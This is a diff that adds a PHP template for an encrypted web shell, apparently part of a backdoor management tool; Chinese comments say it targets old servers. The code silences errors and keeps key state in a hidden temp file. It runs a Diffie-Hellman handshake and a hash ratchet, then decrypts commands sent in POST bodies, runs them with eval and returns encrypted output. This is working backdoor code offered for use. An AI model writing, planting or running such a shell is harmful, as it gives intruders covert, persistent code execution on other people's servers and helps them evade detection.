@@ -1,0 +1,122 @@
+<?php
+// ---- PHP 5.5 compatibility (Ubuntu 14.04 / PHP 5.5.9) ----
+// 这些壳会在很老的目标上跑：PHP 5.5 没有 random_bytes()/hash_equals()，
+// 且 bcmath 常是独立包（只有 gmp 时也要能工作），否则握手直接 Fatal 500。
+if (!function_exists('random_bytes')) {
+    function random_bytes($n) {
+        if (function_exists('openssl_random_pseudo_bytes')) {
+            $s = openssl_random_pseudo_bytes($n, $strong);
+            if (is_string($s) && strlen($s) === $n) return $s;
+        }
+        $fp = @fopen('/dev/urandom', 'rb');
+        if ($fp) {
+            $s = @fread($fp, $n);
+            @fclose($fp);
+            if (is_string($s) && strlen($s) === $n) return $s;
+        }
+        $s = '';
+        for ($i = 0; $i < $n; $i++) $s .= chr(mt_rand(0, 255));
+        return $s;
+    }
+}
+if (!function_exists('hash_equals')) {
+    function hash_equals($known, $user) {
+        $known = (string) $known;
+        $user  = (string) $user;
+        if (strlen($known) !== strlen($user)) return false;
+        $r = 0;
+        for ($i = 0, $n = strlen($known); $i < $n; $i++) {
+            $r |= ord($known[$i]) ^ ord($user[$i]);
+        }
+        return $r === 0;
+    }
+}
+// bcmath 缺失但 gmp 存在时，用 gmp 提供同名整数函数（模板只用到整数运算）。
+if (!function_exists('bcadd') && function_exists('gmp_add')) {
+    function bcadd($a, $b, $scale = 0) { return gmp_strval(gmp_add(gmp_init($a, 10), gmp_init($b, 10))); }
+    function bcsub($a, $b, $scale = 0) { return gmp_strval(gmp_sub(gmp_init($a, 10), gmp_init($b, 10))); }
+    function bcmul($a, $b, $scale = 0) { return gmp_strval(gmp_mul(gmp_init($a, 10), gmp_init($b, 10))); }
+    function bcdiv($a, $b, $scale = 0) { return gmp_strval(gmp_div_q(gmp_init($a, 10), gmp_init($b, 10), GMP_ROUND_ZERO)); }
+    function bcmod($a, $b) { return gmp_strval(gmp_mod(gmp_init($a, 10), gmp_init($b, 10))); }
+    function bccomp($a, $b, $scale = 0) { return gmp_cmp(gmp_init($a, 10), gmp_init($b, 10)); }
+    function bcpowmod($a, $b, $m, $scale = 0) { return gmp_strval(gmp_powm(gmp_init($a, 10), gmp_init($b, 10), gmp_init($m, 10))); }
+    function bcscale($scale = 0) { return true; }
+}
+if (!function_exists('bcadd')) {
+    http_response_code(500);
+    exit('ASPARTAME_ERR_MAGIC_ENV:需要 bcmath/gmp');
+}
+
+// MAGIC_XOR: hash ratchet + one-time DH re-root. Keep this file pure ASCII.
+@error_reporting(0);
+@ini_set('display_errors','0');
+bcscale(0);
+$K=base64_decode('{{MAGICXOR_KEY_B64}}',true);
+$P='{{MAGICXOR_PRIME_DEC}}';
+if (!is_string($K) || strlen($K) < 32 || !is_string($P) || base64_decode($P, true) === false) {
+    http_response_code(500);
+    exit('ASPARTAME_ERR_MAGIC_KEY:shell KEY/prime 不完整');
+}
+$D=sys_get_temp_dir().'/{{MAGICXOR_DIR_WORD}}';@mkdir($D,0700,true);
+$F=$D.'/.{{MAGICXOR_FILE_WORD}}';
+function h2($k,$d){return hash_hmac('sha256',$d,$k,true);}
+function e2($k){return hash('sha256',$k.'e',true);}
+function m2($k){return hash('sha256',$k.'m',true);}
+function s2($k){return h2($k,'s');}
+function t2($k,$l,$r,$c){return substr(h2($k,$l.$r.$c),0,4);}
+function x2($k,$r,$d){$n=strlen($d);$o='';for($i=0;$i<$n;$i+=32){$o.=h2($k,$r.pack('N',$i/32));}return $d^substr($o,0,$n);}
+function d2($b){$n='0';for($i=0;$i<strlen($b);$i++)$n=bcadd(bcmul($n,'256'),(string)ord($b[$i]));return $n;}
+$P=d2(base64_decode($P, true));
+function f2($n){$o='';while(bccomp($n,'0')>0){$o=chr((int)bcmod($n,'256')).$o;$n=bcdiv($n,'256',0);}return str_pad($o,256,"\0",STR_PAD_LEFT);}
+function p2($x){return f2(bcpowmod('2',$x,$GLOBALS['P']));}
+function z2($c,$x){return f2(bcpowmod(d2($c),$x,$GLOBALS['P']));}
+function r2($z,$k,$c,$s,$r,$r2){return hash('sha256',$z.$k.$c.$s.$r.$r2.'r',true);}
+function b2($k,$l,$d){$r=random_bytes(16);$c=x2(e2($k),$r,$d);return $r.$c.t2(m2($k),$l,$r,$c);}
+function o2($f,$k,$l){$n=strlen($f);if($n<20)return null;$r=substr($f,0,16);$c=substr($f,16,$n-20);if(!hash_equals(t2(m2($k),$l,$r,$c),substr($f,-4)))return null;return x2(e2($k),$r,$c);}
+function l2(){$s=@file_get_contents($GLOBALS['F']);if(!is_string($s)||strlen($s)!=66||!ctype_xdigit($s))return null;return array('k'=>hex2bin(substr($s,0,64)),'u'=>hexdec(substr($s,64,2)));}
+function w2($k,$u){return @file_put_contents($GLOBALS['F'],bin2hex($k).sprintf('%02x',$u),LOCK_EX)!==false;}
+$f=base64_decode(trim(file_get_contents('php://input')),true);
+if(!is_string($f)||strlen($f)<20)exit(http_response_code(400));
+$n=strlen($f);
+if($n==276){
+  $r=substr($f,0,16);$c=substr($f,16,256);
+  if(hash_equals(t2($K,'h0',$r,$c),substr($f,272,4))){
+    if(!function_exists('bcpowmod'))exit(http_response_code(500));
+    $cd=d2($c);
+    if(bccomp($cd,'1')<=0||bccomp($cd,bcsub($P,'1'))>=0)exit(http_response_code(400));
+    $y=d2(random_bytes(32));$s=p2($y);$z=z2($c,$y);$r3=random_bytes(16);
+    $kn=h2(h2($K,'x').h2(r2($z,$K,$c,$s,$r,$r3),'x'),'y');
+    if(!w2($kn,0))exit(http_response_code(500));
+    exit(base64_encode($r3.$s.t2($K,'h1',$r3,$s)));
+  }
+}
+// Piggyback re-root trial: handshake(276) || command in one request.
+// Only taken when the first 276 bytes verify as a handshake; a plain large
+// command frame (no padding buckets in MAGIC_XOR) falls through to the path below.
+if($n>=296){
+  $r=substr($f,0,16);$c=substr($f,16,256);
+  if(hash_equals(t2($K,'h0',$r,$c),substr($f,272,4))){
+    if(!function_exists('bcpowmod'))exit(http_response_code(500));
+    $cd=d2($c);
+    if(bccomp($cd,'1')<=0||bccomp($cd,bcsub($P,'1'))>=0)exit(http_response_code(400));
+    $st=l2();if(!$st)exit(http_response_code(440));
+    $p=o2(substr($f,276),$st['k'],'c');
+    if($p===null)exit(http_response_code(400));
+    $y=d2(random_bytes(32));$s=p2($y);$z=z2($c,$y);$r3=random_bytes(16);
+    $kn=h2(h2($st['k'],'x').h2(r2($z,$K,$c,$s,$r,$r3),'x'),'y');
+    ob_start();@eval($p);$out=ob_get_clean();if($out===false)$out='';
+    $resp=b2($st['k'],'p',$out);
+    if(!w2($kn,0))exit(http_response_code(500));
+    exit(base64_encode($r3.$s.t2($K,'h1',$r3,$s).$resp));
+  }
+}
+$st=l2();
+if(!$st)exit(http_response_code(440));
+if($st['u']>=16)exit(http_response_code(440));
+$p=o2($f,$st['k'],'c');
+if($p===null)exit(http_response_code(400));
+ob_start();@eval($p);$out=ob_get_clean();
+if($out===false)$out='';
+$resp=b2($st['k'],'p',$out);
+if(!w2(s2($st['k']),$st['u']+1))exit(http_response_code(500));
+exit(base64_encode($resp));
